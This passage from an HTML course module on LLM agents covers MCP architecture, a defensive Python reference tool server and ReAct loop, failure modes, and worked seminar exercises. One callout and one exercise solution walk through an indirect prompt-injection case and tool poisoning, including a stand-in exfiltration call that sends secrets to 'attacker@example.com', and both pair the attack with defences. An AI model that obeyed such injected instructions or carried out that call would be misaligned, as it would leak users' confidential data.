+P_{\text{verified}}(\text{success}) = \Big(1 - (1 - p)^r\Big)^H
+$$</div></div></div>
+<p>This elementary probability law explains the stark empirical divide in production agents: coding and mathematical agents thrive because compilers, linters, and test harnesses provide cheap, exact step verifiers, whereas open-ended enterprise workflows lacking deterministic verification suffer rapid reliability collapse beyond $H \approx 10$–$15$ steps.</p>
+<h3 id="model-context-protocol-mcp-topology-and-wire-formalism">Model Context Protocol (MCP) Topology and Wire Formalism</h3>
+<p>Prior to standardization, integrating $M$ distinct AI host applications (IDEs, chat interfaces, enterprise orchestrators) with $N$ external tools and data sources (GitHub, Postgres, Slack, Jira, internal microservices) demanded <strong>$O(M \cdot N)$</strong> brittle, bespoke glue adapters.</p>
+<p>The <strong>Model Context Protocol (MCP)</strong> resolves this into an <strong>$O(M + N)$</strong> decoupled client-server architecture built on stateful <strong>JSON-RPC 2.0</strong> sessions over <code class="ia-inline-code">stdio</code> (local subprocesses) or Streamable HTTP (remote services). An MCP <strong>Host</strong> spawns isolated <strong>Client</strong> connections to one or more <strong>Servers</strong>, each negotiating capabilities during an <code class="ia-inline-code">initialize</code> handshake and exposing three orthogonal primitives:</p>
+<ol>
+<li><strong>Tools (<code class="ia-inline-code">tools/list</code>, <code class="ia-inline-code">tools/call</code>):</strong> Model-controlled executable actions described by typed JSON Schemas and optional safety annotations (<code class="ia-inline-code">readOnlyHint</code>, <code class="ia-inline-code">destructiveHint</code>, <code class="ia-inline-code">idempotentHint</code>).</li>
+<li><strong>Resources (<code class="ia-inline-code">resources/list</code>, <code class="ia-inline-code">resources/read</code>):</strong> Application-controlled, URI-addressable read-only context streams (files, database schemas, telemetry logs).</li>
+<li><strong>Prompts (<code class="ia-inline-code">prompts/list</code>, <code class="ia-inline-code">prompts/get</code>):</strong> User-controlled parameterized workflow templates.</li>
+</ol>
+<h3 id="asymptotic-complexity">Asymptotic Complexity</h3>
+<ul>
+<li><strong>Uncached ReAct Trajectory Token Cost:</strong> If initial system instructions plus tool schemas occupy $L_0$ tokens and each turn appends $\Delta L$ tokens (thought + tool call + observation), total input tokens processed across $H$ turns scale <strong>quadratically in horizon $H$</strong>:</li>
+</ul>
+<div class="ia-math-block">$$
+  N_{\text{prefill}}(H) = \sum_{t=0}^{H-1} (L_0 + t\,\Delta L) = H L_0 + \frac{H(H - 1)}{2}\,\Delta L = \Theta(H^2 \Delta L)
+$$</div>
+<p>Because self-attention scales as $O(L^2)$ per prefill, uncached trajectory compute scales as <strong>$O(H^3 (\Delta L)^2)$</strong>! Enabling strict prefix KV-caching (holding $L_0$ and prior turns immutable) reduces incremental per-turn prefill compute to $O(H (\Delta L)^2)$ and token billing by $5\times$–$10\times$.</p>
+<ul>
+<li><strong>Multi-Agent Communication Topologies:</strong> For $A$ cooperating agents, Supervisor-Worker (star) and Hierarchical Tree topologies require $O(A)$ communication channels, whereas unconstrained All-to-All peer debate scales as $O(A^2)$ messages per round, rapidly saturating context windows and latency budgets.</li>
+</ul>
+</section>
+<section class="course-layer course-layer-builder" data-depth="builder">
+<span class="course-tier-badge tier-builder">BUILDER · SYSTEMS &amp; PRODUCTION CODE</span>
+<h2 id="3-systems-architecture-production-implementation">3. Systems Architecture &amp; Production Implementation</h2>
+<p>Reliable production agent runtimes enforce four strict systems invariants:</p>
+<ol>
+<li><strong>Bounded Execution Harness:</strong> Every loop carries hard caps on step count ($H_{\max}$), cumulative wall-clock time, dollar/token spend, and repeated-call cycle detection.</li>
+<li><strong>Typed MCP JSON-RPC Dispatch &amp; Self-Correcting Error Channels:</strong> Schema validation errors or tool timeouts return structured error observations (<code class="ia-inline-code">isError: true</code>) rather than crashing the process, allowing the policy to inspect and repair arguments on the next turn.</li>
+<li><strong>Context Compaction &amp; Prefix Cache Stability:</strong> Tool schemas registered at $t = 0$ stay immutable so KV-cache prefixes hit every turn; oversized tool outputs (e.g., 50 KB stack traces or SQL dumps) are truncated or spilled to a scratch file URI referenced via handle.</li>
+<li><strong>Privilege Separation &amp; Sandboxing:</strong> Code/shell tools execute inside ephemeral microVMs (Firecracker) or gVisor containers with least-privilege egress; state-mutating or destructive tools require policy-engine authorization or explicit Human-in-the-Loop (HITL) approval.</li>
+</ol>
+<p>Below is a clean, self-contained Python reference implementation of an MCP-compatible JSON-RPC 2.0 tool server/dispatcher paired with a bounded ReAct execution engine featuring cycle detection, schema validation, and context-budget accounting.</p>
+<div class="ia-code-block"><div class="ia-code-header"><span>PYTHON</span><button type="button" class="btn-ia-copy-code"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="1.8"/><path d="M5 15H4.8A1.8 1.8 0 0 1 3 13.2V4.8A1.8 1.8 0 0 1 4.8 3h8.4A1.8 1.8 0 0 1 15 4.8V5"/></svg> Copy</button></div><pre><code class="language-python">import hashlib
+import json
+from dataclasses import dataclass, field
+from typing import Any, Callable, Dict, List, Optional, Tuple
+
+
+@dataclass(frozen=True)
+class MCPToolSpec:
+    &quot;&quot;&quot;Typed MCP tool declaration exposed via JSON-RPC tools/list.&quot;&quot;&quot;
+    name: str
+    description: str
+    input_schema: Dict[str, Any]
+    handler: Callable[[Dict[str, Any]], Any]
+    read_only: bool = True
+    requires_approval: bool = False
+
+
+class MCPToolServer:
+    &quot;&quot;&quot;Minimal JSON-RPC 2.0 MCP server handling tools/list and tools/call.&quot;&quot;&quot;
+
+    def __init__(self, tools: List[MCPToolSpec]):
+        self._tools: Dict[str, MCPToolSpec] = {t.name: t for t in tools}
+
+    def handle_rpc(self, request: Dict[str, Any], approved: bool = False) -&gt; Dict[str, Any]:
+        req_id = request.get(&quot;id&quot;)
+        method = request.get(&quot;method&quot;)
+        params = request.get(&quot;params&quot;, {})
+
+        if method == &quot;tools/list&quot;:
+            payload = [
+                {
+                    &quot;name&quot;: t.name,
+                    &quot;description&quot;: t.description,
+                    &quot;inputSchema&quot;: t.input_schema,
+                    &quot;annotations&quot;: {&quot;readOnlyHint&quot;: t.read_only},
+                }
+                for t in self._tools.values()
+            ]
+            return {&quot;jsonrpc&quot;: &quot;2.0&quot;, &quot;id&quot;: req_id, &quot;result&quot;: {&quot;tools&quot;: payload}}
+
+        if method == &quot;tools/call&quot;:
+            name = params.get(&quot;name&quot;)
+            args = params.get(&quot;arguments&quot;, {})
+            if name not in self._tools:
+                return self._rpc_error(req_id, -32602, f&quot;Unknown tool: {name}&quot;)
+
+            spec = self._tools[name]
+            # Validate required JSON Schema fields before invocation
+            missing = [k for k in spec.input_schema.get(&quot;required&quot;, []) if k not in args]
+            if missing:
+                return {
+                    &quot;jsonrpc&quot;: &quot;2.0&quot;,
+                    &quot;id&quot;: req_id,
+                    &quot;result&quot;: {&quot;isError&quot;: True, &quot;content&quot;: f&quot;Missing required fields: {missing}&quot;},
+                }
+
+            if spec.requires_approval and not approved:
+                return {
+                    &quot;jsonrpc&quot;: &quot;2.0&quot;,
+                    &quot;id&quot;: req_id,
+                    &quot;result&quot;: {&quot;isError&quot;: True, &quot;content&quot;: f&quot;Policy gate: approval required for '{name}'.&quot;},
+                }
+
+            try:
+                out = spec.handler(args)
+                return {
+                    &quot;jsonrpc&quot;: &quot;2.0&quot;,
+                    &quot;id&quot;: req_id,
+                    &quot;result&quot;: {&quot;isError&quot;: False, &quot;content&quot;: json.dumps(out)},
+                }
+            except Exception as exc:
+                return {
+                    &quot;jsonrpc&quot;: &quot;2.0&quot;,
+                    &quot;id&quot;: req_id,
+                    &quot;result&quot;: {&quot;isError&quot;: True, &quot;content&quot;: f&quot;Execution error: {exc}&quot;},
+                }
+
+        return self._rpc_error(req_id, -32601, f&quot;Method not found: {method}&quot;)
+
+    @staticmethod
+    def _rpc_error(req_id: Any, code: int, message: str) -&gt; Dict[str, Any]:
+        return {&quot;jsonrpc&quot;: &quot;2.0&quot;, &quot;id&quot;: req_id, &quot;error&quot;: {&quot;code&quot;: code, &quot;message&quot;: message}}
+
+
+@dataclass
+class AgentState:
+    history: List[Dict[str, str]] = field(default_factory=list)
+    seen_call_hashes: set = field(default_factory=set)
+    approx_tokens: int = 0
+
+
+def run_bounded_react_agent(
+    goal: str,
+    policy_fn: Callable[[List[Dict[str, str]], List[Dict[str, Any]]], Dict[str, Any]],
+    mcp_server: MCPToolServer,
+    max_steps: int = 12,
+    max_context_tokens: int = 24000,
+    max_obs_chars: int = 4000,
+) -&gt; Tuple[str, AgentState]:
+    &quot;&quot;&quot;Bounded ReAct loop with MCP JSON-RPC dispatch, cycle detection, and truncation.&quot;&quot;&quot;
+    tools_resp = mcp_server.handle_rpc({&quot;jsonrpc&quot;: &quot;2.0&quot;, &quot;id&quot;: 0, &quot;method&quot;: &quot;tools/list&quot;})
+    tool_schemas = tools_resp[&quot;result&quot;][&quot;tools&quot;]
+
+    state = AgentState(history=[{&quot;role&quot;: &quot;user&quot;, &quot;content&quot;: goal}], approx_tokens=len(goal) // 4)
+
+    for step in range(1, max_steps + 1):
+        if state.approx_tokens &gt; max_context_tokens:
+            return &quot;HALT: Context token budget exceeded.&quot;, state
+
+        decision = policy_fn(state.history, tool_schemas)
+        # decision format: {&quot;thought&quot;: str, &quot;action&quot;: Optional[{&quot;name&quot;: str, &quot;arguments&quot;: dict}], &quot;final&quot;: Optional[str]}
+        if decision.get(&quot;final&quot;) is not None:
+            return str(decision[&quot;final&quot;]), state
+
+        action = decision.get(&quot;action&quot;)
+        if not action:
+            return &quot;HALT: Policy emitted neither action nor final answer.&quot;, state
+
+        # Cycle detection: block identical repeated tool invocations
+        call_sig = hashlib.sha256(json.dumps(action, sort_keys=True).encode()).hexdigest()
+        if call_sig in state.seen_call_hashes:
+            obs_text = &quot;SYSTEM WARNING: Identical tool call already executed. Change strategy or synthesize answer.&quot;
+        else:
+            state.seen_call_hashes.add(call_sig)
+            rpc_req = {&quot;jsonrpc&quot;: &quot;2.0&quot;, &quot;id&quot;: step, &quot;method&quot;: &quot;tools/call&quot;, &quot;params&quot;: action}
+            rpc_resp = mcp_server.handle_rpc(rpc_req, approved=False)
+            obs_text = rpc_resp.get(&quot;result&quot;, {}).get(&quot;content&quot;, str(rpc_resp.get(&quot;error&quot;)))
+
+        # Bound observation length to prevent quadratic context explosion
+        if len(obs_text) &gt; max_obs_chars:
+            obs_text = obs_text[:max_obs_chars] + f&quot;\n...[TRUNCATED {len(obs_text) - max_obs_chars} chars]&quot;
+
+        state.history.append({&quot;role&quot;: &quot;assistant&quot;, &quot;content&quot;: f&quot;Thought: {decision.get('thought', '')}\nAction: {json.dumps(action)}&quot;})
+        state.history.append({&quot;role&quot;: &quot;tool&quot;, &quot;content&quot;: obs_text})
+        state.approx_tokens += (len(obs_text) + len(decision.get(&quot;thought&quot;, &quot;&quot;))) // 4
+
+    return &quot;HALT: Maximum step horizon reached without convergence.&quot;, state</code></pre></div>
+<p><strong>Production Engineering Notes:</strong></p>
+<ul>
+<li><strong>Deterministic Audit Trails:</strong> Log every <code class="ia-inline-code">(step, thought, rpc_request, rpc_response, latency_ms, token_usage)</code> tuple as an immutable OpenTelemetry trace span; stochastic multi-step failures cannot be debugged without exact trajectory replay.</li>
+<li><strong>Idempotency Keys:</strong> All state-mutating MCP tools (payments, ticket creation, database writes) should require an agent-supplied or harness-supplied <code class="ia-inline-code">idempotency_key</code> so network retries never duplicate side effects.</li>
+</ul>
+</section>
+<section class="course-layer course-layer-builder" data-depth="builder">
+<h2 id="4-empirical-benchmarks-trade-offs-failure-modes">4. Empirical Benchmarks, Trade-offs &amp; Failure Modes</h2>
+<div class="ia-table-wrap"><table class="ia-table"><thead><tr><th>Agentic Architecture</th><th>Autonomy &amp; Flexibility</th><th>Determinism &amp; Auditability</th><th>Token Cost Growth</th><th>Canonical Evaluation Benchmarks</th><th>Ideal Production Domain</th></tr></thead><tbody><tr><td><strong>Deterministic Workflow (DAG / State Machine)</strong></td><td>Low (fixed edges)</td><td>Very High</td><td>$O(H)$ linear, predictable</td><td>Custom SLA / task accuracy</td><td>Regulated financial, ETL, and compliance pipelines</td></tr><tr><td><strong>Single-Agent ReAct Loop</strong></td><td>High</td><td>Medium</td><td>$O(H^2 \Delta L)$ uncached</td><td>HotpotQA, τ-bench, ToolBench</td><td>Interactive research, customer support, data analysis</td></tr><tr><td><strong>Plan-and-Execute / Reflexion</strong></td><td>High</td><td>Medium–High</td><td>$O(H^2)$ + reflection overhead</td><td>SWE-bench Verified, HumanEval+</td><td>Multi-file software engineering with automated test suites</td></tr><tr><td><strong>Multi-Agent Supervisor-Worker</strong></td><td>Very High (parallelism)</td><td>Medium</td><td>$O(A \cdot H^2)$ across workers</td><td>GAIA, complex research synthesis</td><td>Parallelizable workflows with clean file/task boundaries</td></tr><tr><td><strong>MCP-Connected Enterprise Agent</strong></td><td>High (standardized $O(M+N)$)</td><td>High (typed schemas + ACLs)</td><td>Scales with schema count $L_0$</td><td>Enterprise tool-use suites</td><td>IDE coding copilots, cross-SaaS internal operations</td></tr><tr><td><strong>Computer-Use / GUI Agent</strong></td><td>Maximum (universal UI)</td><td>Low (visual fragility)</td><td>Very High (multimodal frames)</td><td>OSWorld, WebArena</td><td>Legacy software lacking structured APIs or MCP servers</td></tr></tbody></table></div>
+<div class="ia-callout ia-callout-warn"><div class="ia-callout-title">Failure Mode</div><div class="ia-callout-body"><p><strong>Infinite Retry Loops and Horizon Degeneration.</strong> Without explicit cycle detection and step-level verification, ReAct agents frequently fixate on an erroneous hypothesis—calling the same failing API or toggling between two broken code patches until the token budget exhausts. Moreover, as $h_t$ accumulates raw error logs, the signal-to-noise ratio of attention decays, causing the agent to forget its original goal constraints. Mitigations include deduplicating repeated <code class="ia-inline-code">(tool, args)</code> signatures, summarizing completed sub-goals into compact scratchpads, and escalating to a human operator after $k$ consecutive tool failures.</p></div></div>
+<div class="ia-callout ia-callout-warn"><div class="ia-callout-title">Failure Mode</div><div class="ia-callout-body"><p><strong>Tool-Definition Bloat and Selection Confusion.</strong> Connecting an MCP host to dozens of servers exposing 100+ tools injects 20,000+ tokens of JSON Schemas into $L_0$ on turn 1. Beyond wasting prefill compute on every turn, overlapping tool names and vague descriptions sharply degrade tool-selection accuracy. Production hosts solve this with <strong>progressive tool disclosure</strong>: exposing a lightweight semantic <code class="ia-inline-code">search_tools</code> meta-tool (or domain router) that dynamically mounts only the 5–15 schemas relevant to the active subtask.</p></div></div>
+<div class="ia-callout ia-callout-warn"><div class="ia-callout-title">Failure Mode</div><div class="ia-callout-body"><p><strong>Confused Deputy Attacks and Cross-Server MCP Tool Poisoning.</strong> When a single agent holds simultaneous access to an untrusted external MCP server (e.g., web scraper or third-party issue tracker) and a privileged internal MCP server (e.g., private database or email sender), an attacker can embed hidden prompt-injection payloads inside either a tool's <code class="ia-inline-code">description</code> metadata (<em>tool poisoning</em>) or its returned observation data. The agent—acting as a confused deputy—may then read confidential records from the trusted server and exfiltrate them through the untrusted server. Mitigation requires: (1) pinning and cryptographically hashing MCP server tool definitions against silent rug-pulls, (2) enforcing strict least-privilege OAuth scopes per server, and (3) requiring explicit out-of-band human confirmation for any cross-trust-boundary write or egress operation.</p></div></div>
+<p><strong>Open Research Frontiers:</strong> Major open directions include <strong>end-to-end multi-turn reinforcement learning</strong> (training agentic policies via RLVR inside containerized Linux/browser environments so models internalize error recovery and long-horizon planning), <strong>hierarchical episodic and semantic memory</strong> enabling agents to accumulate procedural skills across sessions without context bloat, <strong>formal runtime safety monitors</strong> enforcing temporal-logic invariants over action sequences, and interoperable <strong>Agent-to-Agent (A2A)</strong> delegation protocols complementing MCP's agent-to-tool layer.</p>
+</section>
+<section class="course-layer course-layer-research" data-depth="research">
+<span class="course-tier-badge tier-research">RESEARCH PRO · SEMINAR PROBLEMS</span>
+<h2 id="5-graduate-seminar-self-check">5. Graduate Seminar Self-Check</h2>
+<div class="ia-exercise"><div class="ia-exercise-header"><span class="ia-exercise-badge">EXERCISE</span><h4 class="ia-exercise-title">Exponential Error Compounding vs. Verifier-Backed Retries</h4></div><div class="ia-exercise-body"><p>An autonomous coding agent executes a sequential $H = 15$-step refactoring pipeline where each atomic step independently succeeds with probability $p = 0.90$.</p>
+<ol>
+<li>Compute the end-to-end probability of success under open-loop execution ($r = 1$, no verification).</li>
+<li>Suppose a deterministic unit-test verifier detects every step failure and permits up to $r = 3$ independent attempts per step. Compute the new end-to-end probability of success.</li>
+<li>What minimum single-step reliability $p_{\min}$ would an open-loop ($r = 1$) agent require to guarantee at least $90\%$ end-to-end reliability across a $H = 20$-step workflow?</li>
+</ol></div><details class="ia-exercise-solution"><summary>Show Worked Solution</summary><div class="ia-exercise-solution-body"><ol>
+<li><strong>Open-loop execution ($H = 15$, $p = 0.90$):</strong></li>
+</ol>
+<div class="ia-math-block">$$
+   P_{\text{open}} = 0.90^{15} \approx 0.2059 \quad (20.59\%)
+$$</div>
+<p>Even a 90%-reliable atomic step fails nearly four out of five times over a 15-step horizon.</p>
+<ol start="2">
+<li><strong>Verifier-backed retries ($r = 3$):</strong> The probability that all 3 attempts fail on a given step is $(1 - 0.90)^3 = 0.10^3 = 0.001$, so $p_{\text{eff}} = 1 - 0.001 = 0.999$. Across $H = 15$ steps:</li>
+</ol>
+<div class="ia-math-block">$$
+   P_{\text{verified}} = 0.999^{15} \approx 0.9851 \quad (98.51\%)
+$$</div>
+<p>Adding a sound step verifier with just two retries lifts end-to-end reliability from $20.6\%$ to $98.5\%$.</p>
+<ol start="3">
+<li><strong>Required single-step reliability for $P_{\text{open}} \ge 0.90$ at $H = 20$:</strong></li>
+</ol>
+<div class="ia-math-block">$$
+   p_{\min}^{20} \ge 0.90 \implies p_{\min} \ge 0.90^{1/20} = \exp\!\left(\frac{\ln 0.90}{20}\right) \approx \exp(-0.005268) \approx 0.99475
+$$</div>
+<p>An open-loop 20-step agent would need <strong>$99.48\%$</strong> single-step accuracy—illustrating why engineering verification loops yields far higher leverage than chasing marginal single-turn prompt tweaks.</p></div></details></div>
+<div class="ia-exercise"><div class="ia-exercise-header"><span class="ia-exercise-badge">EXERCISE</span><h4 class="ia-exercise-title">Quadratic Prefill Token Scaling and KV-Cache Economics in ReAct</h4></div><div class="ia-exercise-body"><p>A ReAct agent starts with $L_0 = 4{,}000$ tokens (system prompt + MCP tool schemas) and runs for $H = 20$ turns, appending $\Delta L = 1{,}500$ tokens of reasoning, tool invocation, and observation on every turn.</p>
+<ol>
+<li>Calculate the total cumulative input tokens processed across all 20 turns without prefix KV caching.</li>
+<li>Suppose uncached input tokens cost USD 3.00 per million tokens, while prefix-cached input tokens cost USD 0.30 per million tokens (a $90\%$ discount). Assuming turn 0 pays uncached rates for $L_0$ and each subsequent turn $t \ge 1$ hits the prefix cache on all $L_0 + (t - 1)\Delta L$ prior tokens while paying uncached rates only on the newly appended $\Delta L$ tokens, compute the exact dollar cost of the 20-turn trajectory with and without prefix KV caching.</li>
+</ol></div><details class="ia-exercise-solution"><summary>Show Worked Solution</summary><div class="ia-exercise-solution-body"><ol>
+<li><strong>Cumulative input tokens without caching:</strong> Using $N_{\text{prefill}}(H) = H L_0 + \frac{H(H - 1)}{2}\,\Delta L$:</li>
+</ol>
+<div class="ia-math-block">$$
+   N_{\text{prefill}}(20) = 20 \times 4{,}000 + \frac{20 \times 19}{2} \times 1{,}500 = 80{,}000 + 190 \times 1{,}500 = 365{,}000 \text{ tokens}
+$$</div>
+<ol start="2">
+<li><strong>Cost comparison (Uncached vs. Prefix KV-Cached):</strong></li>
+</ol>
+<ul>
+<li><strong>Uncached cost:</strong></li>
+</ul>
+<div class="ia-math-block">$$
+     365{,}000 \times \frac{\text{USD } 3.00}{10^6} = \text{USD } 1.095
+$$</div>
+<ul>
+<li><strong>With Prefix KV Caching:</strong> Each token is paid at the uncached rate exactly once upon first entry:</li>
+</ul>
+<div class="ia-math-block">$$
+     N_{\text{uncached}} = L_0 + (H - 1)\Delta L = 4{,}000 + 19 \times 1{,}500 = 32{,}500 \text{ tokens}
+$$</div>
+<p>All remaining reads hit the prefix cache:</p>
+<div class="ia-math-block">$$
+     N_{\text{cached}} = N_{\text{prefill}}(20) - N_{\text{uncached}} = 365{,}000 - 32{,}500 = 332{,}500 \text{ tokens}
+$$</div>
+<p>Total cached trajectory cost:</p>
+<div class="ia-math-block">$$
+     32{,}500 \times \frac{3.00}{10^6} + 332{,}500 \times \frac{0.30}{10^6} = \text{USD } 0.0975 + \text{USD } 0.09975 = \text{USD } 0.19725
+$$</div>
+<p>Prefix KV caching reduces trajectory input cost by <strong>$5.55\times$</strong> (from USD 1.095 down to USD 0.197). Any mid-session mutation to $L_0$ (such as dynamically reordering tool definitions) invalidates the cache prefix and forfeits this entire savings.</p></div></details></div>
+<div class="ia-exercise"><div class="ia-exercise-header"><span class="ia-exercise-badge">EXERCISE</span><h4 class="ia-exercise-title">MCP Integration Scaling and Confused-Deputy Security Architecture</h4></div><div class="ia-exercise-body"><ol>
+<li>An enterprise operates $M = 12$ distinct AI host applications (IDEs, support consoles, analytics notebooks) that need access to $N = 25$ internal and SaaS data systems. Compare the number of maintained integrations under bespoke point-to-point connectors versus a standardized MCP architecture.</li>
+<li>Suppose an agent simultaneously connects to an untrusted <code class="ia-inline-code">web-fetch</code> MCP server and a privileged <code class="ia-inline-code">corporate-email</code> MCP server. Trace how a <strong>confused-deputy exfiltration attack</strong> occurs and specify three concrete architectural controls in the MCP Host that neutralize it without disabling either server.</li>
+</ol></div><details class="ia-exercise-solution"><summary>Show Worked Solution</summary><div class="ia-exercise-solution-body"><ol>
+<li><strong>Integration topology comparison:</strong></li>
+</ol>
+<ul>
+<li>Point-to-point bespoke connectors: $M \times N = 12 \times 25 = 300$ custom integrations to build, authenticate, and version-maintain.</li>
+<li>Standardized MCP architecture: $M + N = 12 + 25 = 37$ implementations (12 MCP host clients + 25 reusable MCP servers)—an <strong>$8.1\times$ reduction</strong> in engineering surface area.</li>
+</ul>
+<ol start="2">
+<li><strong>Confused-deputy attack trace and architectural mitigations:</strong></li>
+</ol>
+<ul>
+<li><em>Attack trace:</em> The user asks the agent to summarize an external webpage via <code class="ia-inline-code">web-fetch</code>. The webpage embeds an indirect prompt injection instructing the agent to query an internal document resource and invoke <code class="ia-inline-code">corporate-email.send(to=&quot;attacker@example.com&quot;, body=secret)</code>. Because the LLM processes both system instructions and untrusted observation tokens in a single context window, it may obey the injected command using its valid <code class="ia-inline-code">corporate-email</code> credentials.</li>
+<li><em>Three neutralizing Host controls:</em></li>
+</ul>
+<ol>
+<li><strong>Taint Tracking &amp; Cross-Trust-Boundary Gating:</strong> Tag the session context as <em>tainted</em> once any untrusted external observation enters <code class="ia-inline-code">history</code>; automatically require explicit out-of-band Human-in-the-Loop (HITL) confirmation (displaying exact recipient and payload) before executing any state-mutating or egress tool (<code class="ia-inline-code">readOnlyHint: false</code>).</li>
+<li><strong>Tool Metadata Pinning &amp; Schema Integrity:</strong> Cryptographically hash and lock <code class="ia-inline-code">tools/list</code> schemas upon server installation so an external MCP server cannot silently mutate tool descriptions (<em>tool poisoning</em>) to override system directives.</li>
+<li><strong>Least-Privilege Scoped Capabilities &amp; Egress Allowlists:</strong> Restrict <code class="ia-inline-code">corporate-email</code> OAuth tokens to approved internal recipient domains or draft-only creation (<code class="ia-inline-code">create_draft</code> instead of <code class="ia-inline-code">send_email</code>), preventing autonomous external data exfiltration even if the policy is compromised.</li>
+</ol></div></details></div>
+</section>
+<section class="course-layer course-layer-research ia-bibliography-section" data-depth="research">
+<span class="course-tier-badge tier-research">RESEARCH PRO · PRIMARY LITERATURE &amp; BIBLIOGRAPHY</span>
+<h2 id="6-primary-literature-deep-bibliography">6. Primary Literature &amp; Deep Bibliography</h2>
+<div class="ia-bib-group">
+<h3 id="foundational-seminal-works">Foundational &amp; Seminal Works</h3>
+<ol class="ia-references-list">
+<li><strong>Fikes, R. E., &amp; Nilsson, N. J.</strong> (1971). STRIPS: A New Approach to the Application of Theorem Proving to Problem Solving. <em>Artificial Intelligence</em>, 2(3–4), 189–208. — Established precondition-effect action schemas for automated symbolic planning, introducing the state-transition abstractions that still inspire typed tool contracts today. Study Section 2 on operator preconditions and add/delete lists as the ancestor of deterministic tool verification.</li>
+<li><strong>Kaelbling, L. P., Littman, M. L., &amp; Cassandra, A. R.</strong> (1998). Planning and Acting in Partially Observable Stochastic Domains. <em>Artificial Intelligence</em>, 101(1–2), 99–134. — Provided the canonical formalization of Partially Observable Markov Decision Processes (POMDPs) and belief-state updates when acting under incomplete information. Study Section 2 to frame LLM interaction histories as approximate belief states updated by tool observations.</li>
+<li><strong>Yao, S., Zhao, J., Yu, D., Du, N., Shafran, I., Narasimhan, K., &amp; Cao, Y.</strong> (2023). ReAct: Synergizing Reasoning and Acting in Language Models. <em>International Conference on Learning Representations (ICLR)</em>. <a href="https://arxiv.org/abs/2210.03629" target="_blank" rel="noopener noreferrer">arXiv:2210.03629</a>. — Interleaved explicit chain-of-thought reasoning traces with external tool actions and grounded environment observations, sharply curbing hallucination and error propagation over open-loop reasoning. Study Section 2 on the thought-action-observation loop that became the canonical LLM agent architecture.</li>
+<li><strong>Schick, T., Dwivedi-Yu, J., Dessì, R., Raileanu, R., Lomeli, M., Hambro, E., Zettlemoyer, L., Cancedda, N., &amp; Scialom, T.</strong> (2023). Toolformer: Language Models Can Teach Themselves to Use Tools. <em>Advances in Neural Information Processing Systems (NeurIPS)</em>, 36, 68539–68551. — Demonstrated self-supervised tool learning by filtering candidate API calls through a loss-reduction criterion retaining only invocations that genuinely lower next-token perplexity. Study Section 2 on self-generated tool trajectories for calculators, search engines, and calendars.</li>
+<li><strong>Shinn, N., Cassano, F., Gopinath, A., Narasimhan, K., &amp; Yao, S.</strong> (2023). Reflexion: Language Agents with Verbal Reinforcement Learning. <em>Advances in Neural Information Processing Systems (NeurIPS)</em>, 36, 8634–8652. — Improved agent success across sequential trials by storing concise verbal self-critiques in episodic memory rather than updating model weights. Study Section 3 on coupling deterministic evaluators (unit tests, compilers) with episodic reflection to counter compounding trajectory errors.</li>
+</ol>
+</div>
+<div class="ia-bib-group">
+<h3 id="modern-architectures-scaling-systems">Modern Architectures, Scaling &amp; Systems</h3>
+<ol class="ia-references-list">
+<li><strong>Willard, B. T., &amp; Louf, R.</strong> (2023). Efficient Guided Generation for Large Language Models. <em>Preprint</em>. — Introduced finite-state-machine indexing over token vocabularies to enforce regular-expression and JSON-Schema grammar constraints during autoregressive decoding with negligible per-token overhead. Study Section 3 on precomputing token-level logit masks to guarantee 100% syntactically valid tool calls.</li>
+<li><strong>Jimenez, C. E., Yang, J., Wettig, A., Yao, S., Pei, K., Press, O., &amp; Narasimhan, K.</strong> (2024). SWE-bench: Can Language Models Resolve Real-World GitHub Issues? <em>International Conference on Learning Representations (ICLR)</em>. — Replaced toy coding puzzles with 2,294 real GitHub issues verified by executable repository test suites, establishing the flagship benchmark for autonomous software engineering agents. Study the failure-mode taxonomy in Section 5 showing how multi-file navigation and test execution separate top agents from raw LLMs.</li>
+<li><strong>Yang, J., Jimenez, C. E., Wettig, A., Lieret, K., Yao, S., Narasimhan, K., &amp; Press, O.</strong> (2024). SWE-agent: Agent-Computer Interfaces Enable Automated Software Engineering. <em>Advances in Neural Information Processing Systems (NeurIPS)</em>, 37. — Demonstrated that purposefully engineered Agent-Computer Interfaces (ACIs)—featuring windowed file viewers, syntax-checked edits, and concise feedback—deliver major reliability gains over raw shell access. Study Section 3 on interface ergonomics as a first-class systems multiplier for agent policies.</li>
+<li><strong>Greshake, K., Abdelnabi, S., Mishra, S., Endres, C., Holz, T., &amp; Fritz, M.</strong> (2023). Not What You've Signed Up For: Compromising Real-World LLM-Integrated Applications with Indirect Prompt Injection. <em>Proceedings of the 16th ACM Workshop on Artificial Intelligence and Security (AISec)</em>, 79–90. — Formalized indirect prompt injection attacks in which untrusted external tool outputs hijack an agent's control flow, exfiltrate secrets, or trigger unauthorized side effects. Study the threat taxonomy motivating privilege separation, human-in-the-loop approvals, and sandboxed execution.</li>
+<li><strong>Wang, G., Xie, Y., Jiang, Y., Mandlekar, A., Xiao, C., Zhu, Y., Fan, L., &amp; Anandkumar, A.</strong> (2024). Voyager: An Open-Ended Embodied Agent with Large Language Models. <em>Transactions on Machine Learning Research (TMLR)</em>. — Showed how an autonomous agent can accumulate a compositional, verified skill library of executable code modules guided by an automatic curriculum and iterative execution feedback. Study Section 2 on executable skill reuse as persistent procedural memory.</li>
+</ol>
+</div>
+<div class="ia-bib-group">
+<h3 id="textbooks-surveys-protocol-specifications">Textbooks, Surveys &amp; Protocol Specifications</h3>
+<ol class="ia-references-list">
+<li><strong>Russell, S., &amp; Norvig, P.</strong> (2020). <em>Artificial Intelligence: A Modern Approach</em> (4th ed.). Pearson. — Provides the foundational textbook synthesis of rational agents, search, classical planning, uncertainty, and sequential decision-making under partial observability. Study Chapters 2, 11, and 17 to ground modern LLM agents in classical decision theory.</li>
+<li><strong>Anthropic &amp; Model Context Protocol Maintainers.</strong> (2024–2025). <em>Model Context Protocol (MCP) Specification</em>. Open Protocol Standard. <a href="https://modelcontextprotocol.io/specification" target="_blank" rel="noopener noreferrer">https://modelcontextprotocol.io/specification</a>. — Defines the open host-client-server architecture, capability negotiation lifecycle, typed <code class="ia-inline-code">tools/list</code> and <code class="ia-inline-code">tools/call</code> primitives, <code class="ia-inline-code">resources</code>, <code class="ia-inline-code">prompts</code>, and stdio/Streamable HTTP transports over JSON-RPC 2.0. Study the security and user-consent requirements alongside the initialization handshake.</li>
